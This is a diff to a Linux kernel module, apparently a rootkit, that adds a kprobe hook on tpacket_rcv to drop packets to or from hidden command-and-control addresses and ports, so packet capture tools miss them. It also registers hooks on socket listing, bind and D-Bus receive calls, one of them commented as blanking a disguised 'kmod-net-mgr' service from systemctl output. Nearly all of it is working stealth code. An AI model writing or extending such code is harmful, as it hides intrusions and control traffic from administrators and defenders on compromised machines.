@@ -1209,6 +1209,93 @@ static notrace int hook_inet_bind_kp(struct pt_regs *regs)
     return 0;
 }
 
+/* P6 phase 8: tpacket_rcv drop-only on the kprobe backend. C-ABI entry
+ * args: skb=di, dev=si, pt=dx, orig_dev=cx. Same decision as
+ * hooked_tpacket_rcv (hidden C2 IP/port in v4 or v6 headers) but
+ * INT3-safe: NO skb_linearize (pskb_expand_head can sleep/alloc in a
+ * context we do not own) — the header read only touches the linear
+ * area (skb_headlen), and a nonlinear/truncated header fails open to
+ * the original. A hit redirects to the caller with regs->ax =
+ * NET_RX_DROP (NCH_HIDE_CUSTOM keeps the pre_handler's value), which
+ * is exactly what the ftrace tier returns for a dropped packet. */
+static notrace int hook_tpacket_rcv_kp(struct pt_regs *regs)
+{
+    struct sk_buff *skb = (struct sk_buff *)regs->di;
+    struct iphdr *iph;
+    struct ipv6hdr *ip6h;
+    unsigned int linear, hdr_len;
+    __be16 proto;
+
+    if (!skb || (unsigned long)skb < PAGE_SIZE)
+        return 0;
+
+    linear = skb_headlen(skb);
+    proto = skb->protocol;
+
+    if (proto == htons(ETH_P_IP)) {
+        if (linear < sizeof(struct iphdr) || skb->len < sizeof(struct iphdr))
+            return 0;
+        iph = ip_hdr(skb);
+        if (is_hidden_ipv4(iph->daddr) || is_hidden_ipv4(iph->saddr))
+            goto drop;
+        hdr_len = iph->ihl * 4;
+        if (iph->protocol == IPPROTO_TCP) {
+            if (linear < hdr_len + sizeof(struct tcphdr) ||
+                skb->len < hdr_len + sizeof(struct tcphdr))
+                return 0;
+            {
+                struct tcphdr *tcph = (struct tcphdr *)((u8 *)iph + hdr_len);
+                if ((is_hidden_port(ntohs(tcph->dest)) ||
+                     is_hidden_port(ntohs(tcph->source))) &&
+                    (is_hidden_ipv4(iph->saddr) || is_hidden_ipv4(iph->daddr)))
+                    goto drop;
+            }
+        } else if (iph->protocol == IPPROTO_UDP) {
+            if (linear < hdr_len + sizeof(struct udphdr) ||
+                skb->len < hdr_len + sizeof(struct udphdr))
+                return 0;
+            {
+                struct udphdr *udph = (struct udphdr *)((u8 *)iph + hdr_len);
+                if (is_hidden_port(ntohs(udph->dest)) ||
+                    is_hidden_port(ntohs(udph->source)))
+                    goto drop;
+            }
+        }
+    } else if (proto == htons(ETH_P_IPV6)) {
+        if (linear < sizeof(struct ipv6hdr) || skb->len < sizeof(struct ipv6hdr))
+            return 0;
+        ip6h = ipv6_hdr(skb);
+        if (is_hidden_ipv6(&ip6h->daddr) || is_hidden_ipv6(&ip6h->saddr))
+            goto drop;
+        if (ip6h->nexthdr == IPPROTO_TCP) {
+            if (linear < sizeof(struct ipv6hdr) + sizeof(struct tcphdr) ||
+                skb->len < sizeof(struct ipv6hdr) + sizeof(struct tcphdr))
+                return 0;
+            {
+                struct tcphdr *tcph = (struct tcphdr *)((u8 *)ip6h + sizeof(*ip6h));
+                if (is_hidden_port(ntohs(tcph->dest)) ||
+                    is_hidden_port(ntohs(tcph->source)))
+                    goto drop;
+            }
+        } else if (ip6h->nexthdr == IPPROTO_UDP) {
+            if (linear < sizeof(struct ipv6hdr) + sizeof(struct udphdr) ||
+                skb->len < sizeof(struct ipv6hdr) + sizeof(struct udphdr))
+                return 0;
+            {
+                struct udphdr *udph = (struct udphdr *)((u8 *)ip6h + sizeof(*ip6h));
+                if (is_hidden_port(ntohs(udph->dest)) ||
+                    is_hidden_port(ntohs(udph->source)))
+                    goto drop;
+            }
+        }
+    }
+    return 0;
+
+drop:
+    regs->ax = NET_RX_DROP;
+    return NCH_HIDE_CUSTOM;
+}
+
 static struct ftrace_hook hooks[] = {
     HOOK("tcp4_seq_show", hook_tcp4_seq_show_kp, NULL),
     HOOK("tcp6_seq_show", hook_tcp6_seq_show_kp, NULL),
@@ -1216,6 +1303,7 @@ static struct ftrace_hook hooks[] = {
     HOOK("udp6_seq_show", hook_udp6_seq_show_kp, NULL),
     HOOK("unix_seq_show", hook_unix_seq_show_kp, NULL),
     HOOK("sys_bind", hook_inet_bind_kp, NULL),
+    HOOK("tpacket_rcv", hook_tpacket_rcv_kp, NULL),
     /* F15: D-Bus filter — blank kmod-net-mgr.service from systemctl output. */
     KHOOK_KRET("__x64_sys_recvmsg", dbus_recvmsg_entry, dbus_recvmsg_ret,
                sizeof(struct dbus_kret_data)),
